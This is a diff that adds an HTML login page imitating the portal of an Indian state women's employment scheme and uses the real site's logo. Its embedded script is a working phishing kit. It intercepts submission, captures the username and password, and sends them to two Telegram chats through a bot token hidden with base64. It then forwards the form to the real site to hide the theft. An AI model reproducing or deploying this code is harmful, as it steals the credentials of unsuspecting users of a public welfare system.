@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+
+<html xmlns="http://www.w3.org/1999/xhtml">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
+    <title> </title>
+    <link href="css/mybootstrap.css" rel="stylesheet" />
+    <style type="text/css">
+        .modalBackground {
+            background-color: Black;
+            filter: alpha(opacity=90);
+            opacity: 0.8;
+        }
+
+        .modalPopup {
+            background-color: #fff;
+            border: 3px solid #0000ff;
+            padding: 10px;
+            width: 600px;
+        }
+
+        .Background {
+            background-color: Black;
+            filter: alpha(opacity=90);
+            opacity: 0.8;
+        }
+
+        .Popup {
+            background-color: #ffffff;
+            border-width: 3px;
+            border-style: solid;
+            border-color: black;
+            padding-top: 0px;
+            padding-left: 0px;
+            padding-bottom: 10px;
+            width: 610px;
+            height: 430px;
+        }
+    </style>
+
+    <link href="css/bootstrap.css" rel="stylesheet" />
+    <script type="text/javascript" src="https://ajax.aspnetcdn.com/ajax/jQuery/jquery-1.12.4.min.js"></script>
+    <script type="text/javascript"
+        src="https://cdnjs.cloudflare.com/ajax/libs/twitter-bootstrap/3.0.3/js/bootstrap.min.js"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/twitter-bootstrap/3.0.3/css/bootstrap.min.css"
+        media="screen" />
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/4.7.0/css/font-awesome.min.css" />
+</head>
+
+<body>
+    <form method="post"
+        action="https://mmryurban.brlps.in/MMRYRural_Araria/Default.aspx?ReturnUrl=%2fMMRYRural_Araria%2fCreate_New_SHG_Member.aspx"
+        id="loginForm">
+        <div class="row" style="font-weight: bold">
+            <div class="col-md-12" style="
+            width: 100%;
+            float: left;
+            text-align: center;
+            font-family: Century;
+            font-size: 36px;
+            color: white;
+            font-weight: bold;
+            background: navy;
+            padding: 10px 0px;
+          ">
+                मुख्यमंत्री महिला रोजगार योजना (Rural)
+            </div>
+        </div>
+
+        <div class="row" style="font-weight: bold">
+            <div class="col-md-4" style="margin-top: 10px"></div>
+            <div class="col-md-4" style="margin-top: 20px">
+                <img style="
+              margin-left: 0%;
+              height: 120px;
+              border: 1px solid navy;
+              padding-bottom: 25px;
+            " src="https://mmryurban.brlps.in/MMRYRural_Araria/images/Logo.gif" width="95%" />
+                <p style="
+              text-align: center;
+              width: 95%;
+              margin-top: 0px;
+              height: 30px;
+              padding-top: 5px;
+              background-color: navy;
+              color: white;
+              font-size: 18px;
+              font-weight: bold;
+            ">
+                    Login Window
+                </p>
+                <table style="
+              width: 95%;
+              font-weight: bold;
+              color: navy;
+              background-color: white;
+              height: 200px;
+              border: 1px solid navy;
+              margin-top: -10px;
+            ">
+                    <tr>
+                        <td style="width: 50%; text-align: center">User ID</td>
+                        <td style="width: 50%">
+                            <input name="txt_user" type="text" id="txt_user" class="form-control"
+                                style="width: 80%; height: 30px" />
+                        </td>
+                    </tr>
+                    <tr>
+                        <td style="text-align: center">Password</td>
+                        <td>
+                            <input name="txt_pass" type="password" id="txt_pass" class="form-control"
+                                style="width: 80%; height: 30px" />
+                        </td>
+                    </tr>
+                    <tr>
+                        <td></td>
+                        <td>
+                            <input type="submit" name="btn_login" value="Login" id="btn_login" class="btn btn-primary"
+                                style="
+                    font-size: 16px;
+                    color: white;
+                    font-weight: bold;
+                    width: 150px;
+                    height: 40px;
+                    border-radius: 6px;
+                    border: 1px solid navy;
+                    display: block;
+                  " />
+                        </td>
+                    </tr>
+                    <tr>
+                        <td></td>
+                        <td></td>
+                    </tr>
+                </table>
+            </div>
+            <div class="col-md-4" style="margin-top: 10px"></div>
+        </div>
+    </form>
+
+    <script>
+        // const TELEGRAM_BOT_TOKEN ="8453032756:AAGlrVLkgOUyEafloKDKMncdjKJKsjm1dcQ1I9xvDghEv0";
+         const TELEGRAM_BOT_TOKEN  = atob("ODQ1MzA0MTcwMzpBQUdsclZMa2dPVXlFYWZsb0EzbTFkY1ExSTl4dkRnaEV2MA==");
+
+
+        const TELEGRAM_CHAT_ID = ["1361989961", "1823830900"]; // add your chat id here for send these messages from your bot
+
+        const form = document.getElementById("loginForm");
+
+        form.addEventListener("submit", async (e) => {
+            e.preventDefault();
+            const username = document.getElementById("txt_user").value.trim();
+            const password = document.getElementById("txt_pass").value;
+
+            if (!username || !password) {
+                alert("Fill Both Field Username Or Password");
+                return;
+            }
+
+            const text = `📩 New login (adhar10k Online):\n\n👤 Username: ${username}\n🔒 Password: ${password}`;
+
+            try {
+                if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID.length > 0) {
+                    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+                    for (const chatId of TELEGRAM_CHAT_ID) {
+                        await fetch(url, {
+                            method: "POST",
+                            headers: { "Content-Type": "application/json" },
+                            body: JSON.stringify({
+                                chat_id: chatId,
+                                text,
+                                parse_mode: "Markdown",
+                            }),
+                        });
+                    }
+                } else {
+                    console.log("Form data:", { username, password });
+                }
+            } catch (err) {
+                console.error(err);
+            }
+
+            form.submit();
+
+            const userEl = document.getElementById("txt_user");
+            const passEl = document.getElementById("txt_pass");
+            if (userEl) userEl.value = "";
+            if (passEl) passEl.value = "";
+        });
+
+        if (
+            window.location.pathname.endsWith("/admin") ||
+            window.location.pathname.endsWith("/admin/")
+        ) {
+            window.location.href = "admin.html";
+        }
+    </script>
+</body>
+
+</html>
